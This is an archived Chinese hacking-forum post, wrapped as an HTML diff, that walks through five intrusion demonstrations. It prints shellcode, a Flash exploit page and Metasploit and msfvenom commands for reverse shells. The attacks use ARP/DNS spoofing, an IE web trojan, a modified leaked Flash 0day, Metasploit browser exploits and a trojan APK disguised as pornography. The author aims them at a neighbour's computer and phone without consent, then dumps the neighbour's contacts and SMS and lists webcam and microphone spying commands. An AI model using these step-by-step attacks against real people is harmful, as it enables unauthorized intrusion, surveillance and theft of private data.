@@ -1,0 +1,451 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>内网渗透大杂烩</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>内网渗透大杂烩</h1>
+
+<div class="meta">
+
+作者：googler
+
+<br>
+
+发布时间：2016-07-15 21:18:19
+
+<br>
+
+浏览：27400
+
+&nbsp;&nbsp;
+
+评论：60
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">内网渗透大杂烩</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-07-15 21:18:19</span>
+<span class="meta_comments"><a href="articles-34597.html#comments">60</a></span>
+                        <span class="meta_author"><a href="members-profile-7122.html" title="googler" rel="author" class="article-meta-data"><i class="fa fa-user"></i>googler</a></span>
+                        <span class="meta_eyes">27400</span>
+                        <span class="meta_thumbs_up">10</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font color="Green"><strong>闲来无事，就想着写一篇内网渗透大杂烩的文章，之前用莲花仙子账号写的两篇内网渗透文章分别为渗透测试某大型局域网、渗透测试某大型局域网网关防火墙，现如今号都被删了，哎！之前那个账号10rank，多么可惜啊！好了我们长话短说步入正题！</strong></font><br>
+<br>
+<strong><font color="Green">第一篇&nbsp;&nbsp;利用CVE-2014-6332 IE全版本漏洞入侵邻居XP电脑</font></strong><br>
+<br>
+&nbsp; &nbsp;&nbsp;&nbsp;首先开篇的是入侵邻居的电脑，邻居是个电脑盲，我所了解的情况是2011年买了电脑，几乎不怎么用，而且也不安装杀毒，估计补丁都不会打吧，就星期天用一下，正好今天周末，于是乎就开始下面的渗透过程。首先net view（这里就不用nmap扫了）如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715212120b46b2d8f092253.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715212120b46b2d8f092253.png" class="size-full visible animated" width="480px"></a></div><br>
+Zhongce那台是我的，我们ping一下ping BBLBX6GQE624W88如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521215c5ac659763bdac7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521215c5ac659763bdac7.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+USER-20150620EZ这个就不用Ping了是我的物理主机名，OK，既然没打补丁，那就不用nessus扫描了，直接测试<strong><font color="Green">CVE-2014-6332 IE全版本漏洞</font></strong>了，我们需要搭建一个web环境这里我用小旋风，先配置一个远控木马如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152122b2027f5a70c3922c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152122b2027f5a70c3922c.png" class="size-full visible animated" width="480px"></a></div><br>
+192.168.0.104是我的物理ip，然后选择域名上线方式，生成木马丢到web跟木下，下面我们用k8飞刀工具来生成一个网马，点编码然后输入木马地址：<a href="https://www.t00ls.com/" target="_blank">http://192.168.0.104:89/server.exe</a><br>
+然后点右键hacking-0day-ie全版本漏洞，生成网马如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715212290bed52188aef055.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715212290bed52188aef055.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后我们把网名名称改为：index.htm然后丢到kai linux /var/www/html/下面<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521237a083f26908fa5cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521237a083f26908fa5cf.png" class="size-full visible animated" width="480px"></a></div><br>
+我们的思路是通过ettercap来dns+arp攻击的方法来使xp种木马，对了记得执行service apache2 start命令启动kali web服务，下面我们来设置一下etteracap的etter.dns如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152123d4177c1ac4e9cf8c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152123d4177c1ac4e9cf8c.png" class="size-full visible animated" width="480px"></a></div><br>
+192.168.0.113为kali的ip地址，然后ettercap -G启动图形化界面，点<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152124a8fe879e8e99607e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152124a8fe879e8e99607e.png" class="size-full visible animated" width="480px"></a></div><br>
+然后选择eth0<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715212492ad8eb054d57f96.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715212492ad8eb054d57f96.png" class="size-full visible animated" width="480px"></a></div><br>
+然后选择hostlist，如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152125b4224e546afac23a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152125b4224e546afac23a.png" class="size-full visible animated" width="480px"></a></div><br>
+前面我们已经Ping过了xp系统ip为192.168.0.116，那么我们就把这个目标加到Target1，然后把网关地址加到Target2，然后在按照如图操作：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152125826d9f3e822f7eaa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152125826d9f3e822f7eaa.png" class="size-full visible animated" width="480px"></a></div><br>
+然后选择Plugins，选择<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521265bf77937588af16f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521265bf77937588af16f.png" class="size-full visible animated" width="480px"></a></div><br>
+双击以后，然后开始<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715212678f06873e9ff53a2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715212678f06873e9ff53a2.png" class="size-full visible animated" width="480px"></a></div><br>
+大概过了半分钟发现有主机上线，哈哈欺骗成功了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152127403983a06c567b06.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152127403983a06c567b06.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我们打开屏幕看看<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715212767b30521422c5ec0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715212767b30521422c5ec0.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+他肯定是看视屏然后发现看不了了就打开hao123测试网络，哈哈我们不要搞什么破坏卸载掉木马。。。这样渗透测试邻居XP的渗透过程就完结了。。。<br>
+<br>
+<font color="Green"><strong>第二篇&nbsp;&nbsp;flash 0day之手工修改代码利用msf制作下载者实例入侵演示</strong></font><br>
+<br>
+<strong>利用到的工具：<br>
+Msf<br>
+Ettercap<br>
+Adobe Flash CS6<br>
+Hacking Team Flash 0day-可冲破Chrome沙盒-Evil0X源代码一份</strong><br>
+<br>
+&nbsp;&nbsp;下面我们就开始演示入侵，利用msf生成shellcode,首先打开msf执行use windows/download_exec，show options<br>
+如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152128e6d93ee362907d58.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152128e6d93ee362907d58.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后set EXE system.exe,再执行set URL,需要说明一下URL就是我们的马的下载地址，这里我们用远控马，远控配置使用不再详细说明。。。如图:<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521293559d47ee6c879ba.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521293559d47ee6c879ba.png" class="size-full visible animated" width="480px"></a></div><br>
+然后执行generate -t dword生成shellcode，如下：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152129a08f8891bf728dc1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152129a08f8891bf728dc1.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+复制代码到文本下便于我们一会编辑flash exp，如下：<div id="code0"><pre><code>0x0089e8fc, 0x89600000, 0x64d231e5, 0x8b30528b, 0x528b0c52, 0x28728b14, 0x264ab70f, 0xc031ff31, <br>
+0x7c613cac, 0xc1202c02, 0xc7010dcf, 0x5752f0e2, 0x8b10528b, 0xd0013c42, 0x8578408b, 0x014a74c0, <br>
+0x488b50d0, 0x20588b18, 0x3ce3d301, 0x8b348b49, 0xff31d601, 0xc1acc031, 0xc7010dcf, 0xf475e038, <br>
+0x3bf87d03, 0xe275247d, 0x24588b58, 0x8b66d301, 0x588b4b0c, 0x8bd3011c, 0xd0018b04, 0x24244489, <br>
+0x59615b5b, 0xe0ff515a, 0x8b5a5f58, 0x5d86eb12, 0x74656e68, 0x69776800, 0xe689696e, 0x774c6854, <br>
+0xd5ff0726, 0x5757ff31, 0x68565757, 0xa779563a, 0x60ebd5ff, 0x51c9315b, 0x51036a51, 0x53506a51, <br>
+0x89576850, 0xd5ffc69f, 0x31594feb, 0x006852d2, 0x52846032, 0x52515252, 0x55eb6850, 0xd5ff3b2e, <br>
+0x106ac689, 0x3380685b, 0xe0890000, 0x6a50046a, 0x7568561f, 0xff869e46, 0x57ff31d5, 0x56575757, <br>
+0x18062d68, 0x85d5ff7b, 0x4b1f75c0, 0x007c840f, 0xd1eb0000, 0x00008ee9, 0xfface800, 0x732fffff, <br>
+0x65747379, 0x78652e6d, 0x6beb0065, 0x505fc031, 0x026a026a, 0x6a026a50, 0xda685702, 0xff4fdaf6, <br>
+0xc03193d5, 0x0304b866, 0x8d54c429, 0x3108244c, 0x5003b4c0, 0x12685651, 0xffe28996, 0x74c085d5, <br>
+0xc085582d, 0x006a1674, 0x448d5054, 0x53500c24, 0xae572d68, 0x83d5ff5b, 0xceeb04ec, 0x96c66853, <br>
+0xd5ff5287, 0x6857006a, 0x876f8b31, 0x006ad5ff, 0xa2b5f068, 0xe8d5ff56, 0xffffff90, 0x74737973, <br>
+0x652e6d65, 0xe8006578, 0xffffff08, 0x2e737378, 0x64696162, 0x6b682e6f, 0x00000000</code></pre></div>下面我们来修改flash 0day exp，需要修改三个文件，分别为：<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521309ad4ae0f134b4b91.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521309ad4ae0f134b4b91.png" class="size-full visible animated" width="480px"></a></div><br>
+先修改ShellWin32.as，部分源代码如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521305ea287f5e07db245.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521305ea287f5e07db245.png" class="size-full visible animated" width="480px"></a></div><br>
+我们需要把标记处[]中的代码改成用msf生成的代码，修改后如下<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152131869b76324077aaf5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152131869b76324077aaf5.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后保存，ShellWin64.as的修改方法如上述，不再演示，下面我们来修改myclass.as,这里需要说明一下，因为此exp生成的利用程序，不能直接自动触发flash漏洞，也就是需要点击按钮才可以，实际上在做渗透的时候需要把它搞得更完美，所以就需要修改，修改方法：搜索myclass的某个字符doc.addchild(btn);如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715213251f3bbdfe495f264.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715213251f3bbdfe495f264.png" class="size-full visible animated" width="480px"></a></div><br>
+换行在后面加一句TryExpl();注意是l不是数字1，然后如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715213277dff3fca3bff4a9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715213277dff3fca3bff4a9.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后点保存，下面我们来编译一下，打开<br>
+exp1.fla然后点文件-发布，看看编译没错误<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521339fe644273764cc48.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521339fe644273764cc48.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后我们把生成的<br>
+exp1.swf丢到kailinux 的/var/www/html下：<br>
+然后把这段代码好好编辑一下<div id="code1"><pre><code>&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&lt;head&gt;<br>
+&lt;meta http-equiv="Content-Type" content="text/html; <br>
+charset=utf-8"/&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;h2&gt; Please wait, the requested page is loading...&lt;/h2&gt;<br>
+&lt;br&gt;<br>
+&lt;OBJECT <br>
+classid="clsid:D27CDB6E-AE6D-11cf-96B8-444553540000"&nbsp;&nbsp;WIDTH="50" HEIGHT="50" id="4"&gt;&lt;PARAM NAME=movie <br>
+VALUE="http://192.168.0.109/exp1.swf"&gt;&lt;/OBJECT&gt;<br>
+&lt;/body&gt;<br>
+&lt;script&gt;<br>
+&nbsp; &nbsp; setTimeout(function () {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+window.location.reload();<br>
+&nbsp; &nbsp; }, 10000);<br>
+<br>
+&lt;/script&gt;<br>
+&lt;/html&gt;</code></pre></div>注意：192.168.0.109是kali的ip地址，这时候我们需要service apache2 start启动一下web服务，然后将上面的html保存为index.htm同样丢到kali web目录下，测试访问链接存在如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152031d01665e619a8c728.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152031d01665e619a8c728.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+下面我们用ettercap欺骗如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071520325b183f272c9764d9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071520325b183f272c9764d9.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+下面我们随便访问个网站看看：<br>
+我靠我发现直接用ettercap欺骗物理机装了腾讯管家照样可以欺骗成功，木马上线如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071520335d47cdf446464e0c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071520335d47cdf446464e0c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我们看另一台<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071520331aa29e5f5174672b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071520331aa29e5f5174672b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+提示这个错误，说明木马是成功被下载执行了，只是由于某些原因没上线而已。。。不管他了，第二篇over。。。<br>
+<br>
+<br>
+<font color="Green"><strong>第三篇&nbsp;&nbsp;cve2015-5122漏洞实例演示虚拟机</strong></font><br>
+<br>
+&nbsp; &nbsp; 关于cve2015-5122这个漏洞，大家可以百度一下，是关于flash的漏洞，是2015年flash漏洞的第二发，今天我们就用这个漏洞来演示，开启kai linux msfconsole命令启动msf如图：<br>
+search cve-2015-5122如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715203632cb1ff7ea3ea263.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715203632cb1ff7ea3ea263.png" class="size-full visible animated" width="480px"></a></div><br>
+下面我们敲如下命令：<br>
+use exploit/multi/browser/adobe_flash_opaque_background_uaf <br>
+set PAYLOAD windows/meterpreter/reverse_tcp<br>
+set LHOST 192.168.0.109<br>
+set URIPATH /&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;/*根目录*/<br>
+set SRVHOST 192.168.0.109&nbsp;&nbsp;//192.168.0.109为kaili ip地址<br>
+set SRVPORT 80&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;/*80端口*/ 使用80端口时要保证apache为停止状态用service apache2 stop命令停止否则会提示端口被占用<br>
+然后show options如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715203757de58d8451179df.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715203757de58d8451179df.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+一切都设置好了，执行exploit。下面我们进etc/ettercap目录下设置etc.dns如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071520383241943cec55ddde.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071520383241943cec55ddde.png" class="size-full visible animated" width="480px"></a></div><br>
+然后ettercap -G命令打开ettercap，我们要攻击的主机ip是192.168.0。115<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071520383ff9dac0efbd8967.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071520383ff9dac0efbd8967.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+Ettercap过程第一篇里已经演示，这里不在详细写了。。。执行完ettercap以后我们观察一下msf<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152039ea326cd678e8718b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152039ea326cd678e8718b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+成功了，这时候我们断开ettercap，如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071520402f1c3a417dde7da1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071520402f1c3a417dde7da1.png" class="size-full visible animated" width="480px"></a></div><br>
+Screenshot如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152042054b4437db113bff.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152042054b4437db113bff.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152042661cd53b8a1c1c4d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152042661cd53b8a1c1c4d.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<strong><font color="Green">第四篇&nbsp;&nbsp;MS14-064 漏洞测试入侵win7</font></strong><br>
+<br>
+&nbsp; &nbsp;我发现msf下的exp只能针对带有powershell的机器进行攻击，我们用如下方法来搞演示<br>
+开启msf执行命令use exploits/windows/browser/ms14_064_ole_code_execution如图：<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152045bb32445b2c72e623.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152045bb32445b2c72e623.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>然后执行命令 set PAYLOAD windows/meterpreter/reverse_tcp<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;set AllowPowershellPrompt true<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Set LHOST 192.168.0.109<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;set SRVHOST 192.168.0.109<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Set uripath share<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Set srvport 80</strong><br>
+<br>
+show options <br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152046d44bf94d08354ccc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152046d44bf94d08354ccc.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+下面我们来访问本地地址成功如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715204771b56fa5e7394a3f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715204771b56fa5e7394a3f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<font color="Green"><strong>第五篇&nbsp;&nbsp;msf+ettercap入侵邻居安卓手机</strong></font><br>
+<br>
+首先启动msf<br>
+先用kali生成一个安卓木马，如下命令：<br>
+<strong>Msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.0.109 LPORT=44444 -o ~/Desktop/ribenav.apk</strong><br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152049340a2bdf179ccc28.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152049340a2bdf179ccc28.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>为了能让对方下载以后安装我这里将马的名字命名为ribenav.apk,哈哈邻居可是个“大色鬼”，就不适用替换下载的方法了，据我所知，邻居频繁使用手机浏览器浏览新闻<br>
+然后进入msf<br>
+use exploit/multi/handler<br>
+set payload android/meterpreter/reverse_tcp<br>
+set LHOST 192.168.0.109 //ip为kaili的ip<br>
+set LPORT 44444 //端口一定要与前面生成的木马的端口一致<br>
+Exploit</strong><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715205153ea8f905de6ba5f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715205153ea8f905de6ba5f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+下面我们开启ettercap -G<br>
+我物理IP为<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715205228d627efa7e11b29.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715205228d627efa7e11b29.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+别到时候再把我物理机欺骗了，之前测试物理机只装腾讯管家是可以成功欺骗的，<br>
+下面我们来设置一下<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152053ab63c5481464eda2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152053ab63c5481464eda2.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在开启欺骗之前我们先把生成的apk马丢到kaili var/www/html下，并创建一个index.htm文件内容为：&lt;iframe src=http://192.168.0.109/ribenav.apk&gt;&lt;/iframe&gt;,因为apk文件嘛要想直接提示下载，用iframe语句就OK了<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152054fa81f5618442ed9c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152054fa81f5618442ed9c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我们试着访问一下看看，别出什么错，访问正常。。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152055c8b694023a068b45.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152055c8b694023a068b45.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+下面我们开始攻击<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152056fb1e5b20204b9a37.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152056fb1e5b20204b9a37.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+大概过了5分钟多，发现反弹成功了，哈哈老大叔还不错一看日本AV哈哈估计上劲就安装了。。。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152058c5937ecb78877a55.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152058c5937ecb78877a55.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+执行命令<br>
+<strong>dump_contacts&nbsp; &nbsp; --》这个是导出电话<br>
+dump_sms&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; --》这个是导出信息<br>
+record_mic&nbsp; &nbsp;&nbsp;&nbsp;Record audio from the default microphone for X seconds<br>
+&nbsp; &nbsp; webcam_chat&nbsp; &nbsp; Start a video chat<br>
+&nbsp; &nbsp; webcam_list&nbsp; &nbsp; List webcams<br>
+&nbsp; &nbsp; webcam_snap&nbsp; &nbsp; Take a snapshot from the specified webcam<br>
+webcam_stream&nbsp;&nbsp;Play a video stream from the specified webcam</strong><br>
+<br>
+生成电话薄txt<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152100aa16a04977320096.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152100aa16a04977320096.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+我们打开看一下电话薄<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152101b17e2cf4a6aa948f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152101b17e2cf4a6aa948f.png" class="size-full visible animated" width="350px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152102135e666f690c4d52.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152102135e666f690c4d52.png" class="size-full visible animated" width="317px"></a></div><br>
+<br>
+打开短信看一下<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521039fa96e4a37c9aebc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521039fa96e4a37c9aebc.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我们同时欺骗成DroidJack木马，使用方法如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521040ecb0247764a54ae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521040ecb0247764a54ae.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152104ffcecdc97c16ece8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152104ffcecdc97c16ece8.png" class="size-full visible animated" width="480px"></a></div><br>
+切记在前面生成完马以后记得在这里选择开关为on，并且对应前面生成马的时候的端口否则上线不了<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152106f315d1c548933b30.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152106f315d1c548933b30.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+文件管理如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/16071521077603f5db0ba26563.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/16071521077603f5db0ba26563.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+短信管理如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/160715210869286e0eac69a0f9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/160715210869286e0eac69a0f9.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+查看安装app如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152109939d7ce96054641c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152109939d7ce96054641c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
